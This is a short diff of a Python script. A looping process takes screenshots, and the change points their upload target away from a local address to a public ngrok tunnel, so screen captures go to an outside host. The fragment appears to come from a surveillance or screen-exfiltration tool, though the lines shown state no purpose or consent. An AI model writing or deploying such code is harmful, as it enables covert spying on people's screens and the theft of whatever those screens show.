@@ -5,7 +5,7 @@ import io
 import time
 
 # URL to send screenshots to
-server_url = "http://127.0.0.1:5000/upload_screenshot"
+server_url = "https://nonmetamorphous-ungentlemanlike-guillermina.ngrok-free.dev/upload_screenshot"
 
 while True:
     # Take a screenshot
